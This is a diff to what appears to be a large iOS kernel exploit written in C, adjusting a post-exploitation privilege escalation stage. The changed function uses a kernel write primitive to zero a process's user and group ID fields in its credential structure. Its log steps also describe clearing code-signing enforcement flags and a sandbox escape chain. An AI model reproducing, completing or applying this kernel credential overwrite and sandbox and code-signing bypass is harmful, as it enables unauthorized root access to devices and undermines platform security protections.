@@ -32371,8 +32371,10 @@ static void r519_iosurface_probe(void) {
  *   sandbox->extension_set = 0x10
  *
  * posix_cred at ucred+0x18:
- *   +0x00 = cr_uid, +0x04 = cr_ruid, +0x08 = cr_svuid
- *   +0x10 = cr_groups_0, +0x50 = cr_rgid
+ *   +0x00 = cr_uid (abs 0x18), +0x04 = cr_ruid (abs 0x1C),
+ *   +0x08 = cr_svuid (abs 0x20), +0x0C = cr_ngroups (abs 0x24),
+ *   +0x10 = cr_groups[0] (abs 0x28), +0x50 = cr_rgid (abs 0x68),
+ *   +0x54 = cr_svgid (abs 0x6C)
  *
  * SMR decode: required for ucred and task pointers (smr_base=2, T1SZ=0x11 for A16+)
  * ============================================================ */
@@ -32388,8 +32390,10 @@ static void r519_iosurface_probe(void) {
 #define POST_UCRED_CR_UID    0x18
 #define POST_UCRED_CR_RUID   0x1C
 #define POST_UCRED_CR_SVUID  0x20
-#define POST_UCRED_CR_GID    0x24
-#define POST_UCRED_CR_RGID   0x28
+#define POST_UCRED_CR_NGROUPS 0x24
+#define POST_UCRED_CR_GROUPS0 0x28
+#define POST_UCRED_CR_RGID   0x68
+#define POST_UCRED_CR_SVGID  0x6C
 #define POST_CS_VALID     0x00000001
 #define POST_CS_HARD      0x00000100
 #define POST_CS_KILL      0x00000200
@@ -32475,8 +32479,10 @@ static void r520_credential_patch(void) {
         rlog(" 6. Set ucred->posix_cred.cr_uid (+0x%x) = 0\n", POST_UCRED_CR_UID);
         rlog(" 7. Set ucred->posix_cred.cr_ruid (+0x%x) = 0\n", POST_UCRED_CR_RUID);
         rlog(" 8. Set ucred->posix_cred.cr_svuid (+0x%x) = 0\n", POST_UCRED_CR_SVUID);
-        rlog(" 9. Set ucred->posix_cred.cr_gid (+0x%x) = 0\n", POST_UCRED_CR_GID);
-        rlog("10. Set ucred->posix_cred.cr_rgid (+0x%x) = 0\n", POST_UCRED_CR_RGID);
+        rlog(" 9. Set ucred->posix_cred.cr_rgid (+0x%x) = 0\n", POST_UCRED_CR_RGID);
+        rlog("10. Set ucred->posix_cred.cr_svgid (+0x%x) = 0\n", POST_UCRED_CR_SVGID);
+        rlog("    Also zero cr_ngroups (+0x%x) and cr_groups[0] (+0x%x)\n",
+             POST_UCRED_CR_NGROUPS, POST_UCRED_CR_GROUPS0);
         rlog("11. Read proc->csflags (+0x%x)\n", POST_PROC_CSFLAGS);
         rlog("12. Clear CS_HARD|CS_KILL|CS_RESTRICT, set CS_VALID|CS_PLATFORM\n");
         rlog("13. Sandbox escape via indirect chain:\n");
@@ -32561,8 +32567,10 @@ static void r520_credential_patch(void) {
     kwrite32_fn(ucred + POST_UCRED_CR_UID, 0);
     kwrite32_fn(ucred + POST_UCRED_CR_RUID, 0);
     kwrite32_fn(ucred + POST_UCRED_CR_SVUID, 0);
-    kwrite32_fn(ucred + POST_UCRED_CR_GID, 0);
     kwrite32_fn(ucred + POST_UCRED_CR_RGID, 0);
+    kwrite32_fn(ucred + POST_UCRED_CR_SVGID, 0);
+    kwrite32_fn(ucred + POST_UCRED_CR_NGROUPS, 0);
+    kwrite32_fn(ucred + POST_UCRED_CR_GROUPS0, 0);
 
     rlog("Verify: getuid() = %d\n", getuid());
 
